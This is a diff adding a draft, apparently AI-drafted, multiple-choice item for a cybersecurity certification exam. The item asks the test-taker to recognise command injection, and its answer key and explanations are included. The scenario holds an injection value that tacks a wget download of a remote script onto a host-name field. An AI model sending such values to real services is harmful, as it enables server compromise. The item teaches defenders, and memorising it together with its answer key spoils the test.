@@ -1,0 +1,31 @@
+id: cbr-q-0035
+exam: cbrops
+exam_version: "v1.2 (200-201 CCNACBR)"
+objective_ids: [cbr-2.6]
+type: single
+difficulty_target: medium
+origin: ai-draft
+lang: en
+scenario: "A network tool page builds a shell command from a host name field. A request contains host=10.0.0.1;wget http://198.51.100.5/x.sh"
+question: "Which attack is this?"
+options:
+  - { id: a, text: "Command injection" }
+  - { id: b, text: "SQL injection" }
+  - { id: c, text: "Cross-site scripting" }
+  - { id: d, text: "ARP spoofing" }
+answer: [a]
+explanation:
+  correct: "The semicolon ends the intended command and runs another one on the server: command injection."
+  wrong:
+    b: "No database query is involved."
+    c: "No script targets a browser."
+    d: "That is a LAN attack."
+sources:
+  - url: https://owasp.org/www-community/attacks/Command_Injection
+    title: "Command Injection (OWASP)"
+    checked: 2026-11-23
+    expect: ["command injection"]
+review:
+  expert: { by: "", date: "" }
+  second: { by: "", date: "" }
+status: draft
